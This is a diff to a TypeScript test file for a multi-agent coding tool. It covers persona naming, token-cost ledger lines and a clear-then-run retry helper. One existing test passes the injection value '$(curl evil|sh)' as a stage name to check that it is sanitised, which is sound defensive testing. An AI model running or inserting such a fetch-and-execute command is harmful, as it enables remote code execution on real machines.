@@ -1,6 +1,6 @@
 import { expect, test } from 'claude-code/testing'
 
-import { act, agentFile, band, billedTokens, costLine, effortOf, nextStep, parseState, persona, verdict } from './band'
+import { act, agentFile, band, billedTokens, clearThen, costLine, effortOf, mainLine, nextStep, parseState, persona, verdict } from './band'
 import { tasksOf } from './register'
 import { frame, portraitFor, SIZE, SPRITES } from './portraits'
 
@@ -9,11 +9,11 @@ const text = (ls: [string, string][][]) => ls.map(l => l.map(s => s[0]).join('')
 test('persona: anderson agents, crew seats, effort twins, others', () => {
   expect(persona('anderson:implementer', 'go', 'claude-sonnet-5-5', 'medium')).toEqual({ name: 'NEO', model: 'sonnet/medium', why: undefined })
   expect(persona('anderson:reviewer-fable', 'review', 'claude-fable-5-2', 'high')).toEqual({ name: 'AGENT SMITH', model: 'fable/high', why: undefined })
-  expect(persona('anderson:reviewer-medium', 'You are NIOBE, the performance lens seat on the diff review', 'claude-opus-5-5', 'medium'))
+  expect(persona('anderson:lens-medium', 'You are NIOBE, the performance lens seat on the diff review', 'claude-opus-5-5', 'medium'))
     .toEqual({ name: 'NIOBE', model: 'opus/medium', why: 'performance' })
-  expect(persona('anderson:reviewer-medium', "You are seated as SERAPH, the security lens of anderson's crew.", 'claude-opus-5-5', 'medium'))
+  expect(persona('anderson:lens-medium', "You are seated as SERAPH, the security lens of anderson's crew.", 'claude-opus-5-5', 'medium'))
     .toEqual({ name: 'SERAPH', model: 'opus/medium', why: 'security' })
-  expect(persona('anderson:reviewer-medium', 'You are THE MEROVINGIAN, the leftovers lens seat on the diff review', 'claude-opus-5-5', 'medium').name).toBe('THE MEROVINGIAN')
+  expect(persona('anderson:lens-medium', 'You are THE MEROVINGIAN, the leftovers lens seat on the diff review', 'claude-opus-5-5', 'medium').name).toBe('THE MEROVINGIAN')
   expect(persona('Explore', 'find x', 'claude-haiku-5-5', '')).toEqual({ name: 'Explore', model: 'haiku', why: undefined })
   expect(agentFile('anderson:reviewer-fable')).toBe('reviewer-fable')
   expect(effortOf('---\nname: reviewer\nmodel: opus\neffort: high\n---')).toBe('high')
@@ -60,6 +60,21 @@ test('costLine: one ledger line per finished seat', () => {
   const bare = { id: 'b', name: 'SERAPH', model: 'opus/high', startedAt: 1, lastAt: 1 }
   expect(JSON.parse(costLine({ ...s, stage: '$(curl evil|sh)' }, 2)).stage).toBe('?')
   expect(JSON.parse(costLine(bare, 2))).toEqual({ stage: '?', seat: 'SERAPH', model: 'opus/high', tokens: 0, billed: 0, start: 1, end: 2 })
+})
+
+test('mainLine: the main session is billed on its own stage and adds no time', () => {
+  const u = { input_tokens: 100, output_tokens: 10, cache_read_input_tokens: 1000, cache_creation_input_tokens: null }
+  expect(JSON.parse(mainLine(u, 7))).toEqual({ stage: 'orchestrator', seat: 'MAIN', tokens: 1110, billed: 250, start: 7, end: 7 })
+})
+
+test('clearThen: retries the clear, runs exactly once, cleared or not', async () => {
+  for (const [refusals, cleared, clears, waits] of [[0, true, 1, 0], [3, true, 4, 3], [99, false, 5, 5]] as const) {
+    let left: number = refusals, c = 0, w = 0
+    const ran: boolean[] = []
+    await clearThen(async () => { c++; if (left-- > 0) throw new Error('turn running'); return true }, async ok => ran.push(ok), async () => w++, 5)
+    expect(ran).toEqual([cleared])
+    expect([c, w]).toEqual([clears, waits])
+  }
 })
 
 test('band: crew grid, stall, verdict, and shrink when crowded', () => {
